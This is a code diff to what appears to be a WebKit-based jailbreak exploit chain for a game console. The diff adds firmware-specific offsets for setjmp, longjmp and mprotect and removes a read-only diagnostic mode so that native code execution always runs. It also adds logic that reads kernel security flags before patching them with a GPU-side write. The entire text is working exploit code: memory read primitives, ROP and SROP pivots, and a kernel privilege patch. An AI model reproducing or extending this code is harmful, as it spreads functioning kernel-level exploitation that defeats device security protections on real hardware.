@@ -42,7 +42,6 @@ let stage_added = false;
 let graph_snapshot = null;
 let native_context = null;
 let restore_cf_clients = null;
-const NATIVE_EXECUTE = true;
 //#endregion
 
 //#region fixture
@@ -302,7 +301,11 @@ function read_client_module() {
 }
 
 // GOT start: VT (module+0x71a08f0) + 0x1cf000 (claim #384).
-const GOT_OFFSET = 0x736f8f0;
+// 14.00: derived from the verified 14.00 GOT entries — wk_errno_got 0x3352240
+// sits at GOT+0x2950 and wk_strerror_got 0x3352260 at GOT+0x2970 in the
+// 14.22-era slot layout -> GOT base = 0x3352240 - 0x2950 = 0x334f8f0.
+const GOT_FW = (typeof impl !== 'undefined' && 'firmware' in impl) ? String(impl.firmware) : '14.22';
+const GOT_OFFSET = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x334f8f0 : 0x736f8f0;
 const GOT_SCAN_SLOTS = 8192;
 // Module-relative text end must cover the biased 14.10 tail gadget at 0x6ad81fb.
 const TEXT_END = 0x6ae0000;
@@ -413,8 +416,14 @@ function resolve_kernel(module) {
   const gotPage0 = read_memory(module + GOT_OFFSET + 0x0000, 4096, 'GOT_PAGE0');
   const gotPage2 = read_memory(module + GOT_OFFSET + 0x2000, 4096, 'GOT_PAGE2');
   const gotPage3 = read_memory(module + GOT_OFFSET + 0x3000, 4096, 'GOT_PAGE3');
-  const setjmp_fn = read_qword(gotPage3, 0x3e38 - 0x3000);
-  const longjmp_fn = read_qword(gotPage2, 0x2828 - 0x2000);
+  // 14.00: measured on retail 14.00 (2026-12-22) — setjmp/longjmp slots are
+  // shifted -0x70 from the 14.22 positions (0x3dc8/0x27b8); the value delta
+  // stays exactly 0x50 and both sit in the same libcInternal region as
+  // strerror. Found by scanning all external GOT values for delta-0x50 pairs.
+  const LJ_SETJMP_OFF = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x3dc8 : 0x3e38;
+  const LJ_LONGJMP_OFF = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x27b8 : 0x2828;
+  const setjmp_fn = read_qword(gotPage3, LJ_SETJMP_OFF - 0x3000);
+  const longjmp_fn = read_qword(gotPage2, LJ_LONGJMP_OFF - 0x2000);
   const errno_ptr = read_qword(gotPage2, 0x2950 - 0x2000);
   const strerror_ptr = read_qword(gotPage2, 0x2970 - 0x2000);
   // 13.00 GOT[1231]=memcpy; shifted +1323 -> slot 2554 = offset 0x4FD0.
@@ -606,34 +615,6 @@ async function boot_native_stage(handoff) {
 
     const targets = resolve_kernel(module);
 
-    if (!NATIVE_EXECUTE) {
-      // On 14.20 the FontFace client vtable slot 4 is the empty fontPropertyChanged at 0x4021750,
-      // not the 14.10 wk_ret (0x1750).
-      const client_slot4 = read_pointer(module + impl.wk_client_ap + 0x20, 'CLIENT_FONT_PROPERTY_CHANGED');
-      const expect_slot4 = module + impl.wk_client_font_property_changed;
-      if (client_slot4 !== expect_slot4) {
-        beacon(
-          'CLIENT-SLOT4',
-          `slot4=0x${hex64(client_slot4)}|rva=0x${hex64(client_slot4 - module)}|expect=0x${hex64(expect_slot4)}`,
-        );
-        throw new Error('CLIENT_RET_MISMATCH');
-      }
-
-      const fake_vtable = read_memory(module + impl.wk_fake_client_vtable, 64, 'FAKE_CLIENT_VTABLE');
-      const fake_slots = [];
-      for (let slot = 0; slot < 8; slot++) {
-        const value = read_qword(fake_vtable, slot * 8);
-        fake_slots.push('0x' + hex64(value));
-        if (value <= module || value >= module + TEXT_END) throw new Error('FAKE_CLIENT_SLOT_' + slot);
-      }
-      beacon(
-        'NATIVE_READ_ONLY',
-        `module=0x${hex64(module)}|clientAP=0x${hex64(module + impl.wk_client_ap)}|fakeAP=0x${hex64(module + impl.wk_fake_client_vtable)}|functionAP=0x${hex64(targets.ap)}|capture=0x${hex64(targets.capture_target)}|pivot=0x${hex64(targets.pivot_target)}|slots=${fake_slots.join(',')}`,
-      );
-      verdict('READ_ONLY_OK', 'pass');
-      return;
-    }
-
     const capture_target = targets.capture_target;
 
     if (stage_set.delete(target) !== true || stage_set.has(target) === true) throw new Error('STAGE_TARGET_DETACH');
@@ -780,7 +761,12 @@ async function boot_native_stage(handoff) {
 
     // Minimal SROP-only path: skip early diagnostic triggers to avoid the
     // intermittent post-sc-mp+7 crash and shorten the run.
-    const mpSlot = 346 * 8 + 1323 * 8; // 0x3428 mprotect
+    // 14.00: measured mprotect slot — the 14.22 slot (0x3428) is absent from
+    // the 14.00 libkernel cluster; 0x33b8 (= 0x3428 - 0x70, the same shift as
+    // the setjmp/longjmp slots) is present in every run with a KASLR-stable
+    // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
+    // 7-byte mov rax,imm32 prefix, per the verified lk_umtx_op stub note).
+    const mpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
     const mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
     if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY');
 
@@ -3747,6 +3733,24 @@ const p12SfQa = p12fdReadQ(p12_src_off + p12SfPageOff + 0x24);
 const p12SfUtoken = p12fdReadQ(p12_src_off + p12SfPageOff + 0x88);
 probePost('p12fd-secflags', `slide=0x${p12Kslide.toString(16)}|addr=0x${p12SfAddr.toString(16)}|pageOff=0x${p12SfPageOff.toString(16)}|wr=0x${hex32(p12SfWr)}|rd=0x${hex32(p12SfRd)}|flags=0x${p12SfFlags.toString(16)}|target=0x${p12SfTarget.toString(16)}|qa=0x${p12SfQa.toString(16)}|utoken=0x${p12SfUtoken.toString(16)}|k1=${k1Count}`);
 p12fdSpin(150);
+// --- Already-jailbroken short-circuit (detect a prior successful run this boot) ---
+// security_flags is a persistent kernel global. A successful run sets flags|=0x14,
+// the target nibble to 0x8200, +0x24 to 0x10300 and +0x88 to 0x100000000. If all four
+// are already set there has been no reboot since the last jailbreak, so skip the kernel
+// write and the ELF reload and just report done. The p12fd-jb-check beacon logs the raw
+// values every run so the signature can be re-tuned against a clean vs jailbroken boot.
+const p12AlreadyJb =
+  (p12SfFlags & 0x14n) === 0x14n &&
+  (p12SfTarget & 0xff00n) === 0x8200n &&
+  p12SfQa === 0x10300n &&
+  p12SfUtoken === 0x100000000n;
+probePost('p12fd-jb-check', `already=${p12AlreadyJb ? 1 : 0}|flags=0x${p12SfFlags.toString(16)}|target=0x${p12SfTarget.toString(16)}|qa=0x${p12SfQa.toString(16)}|utoken=0x${p12SfUtoken.toString(16)}|k1=${k1Count}`);
+if (p12AlreadyJb) {
+  if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; }
+  verdict('ALREADY_JAILBROKEN|secflags-preset', 'pass');
+  return;
+}
+
 // Patch the GPU source copy with MotoSquid-style flag values (no CPU write to the protected kernel page)
 stage_write64(stage_view, p12_src_off + p12SfPageOff, p12SfFlags | 0x14n);
 stage_write64(stage_view, p12_src_off + p12SfPageOff + 8, (p12SfTarget & ~0xff00n) | 0x8200n);
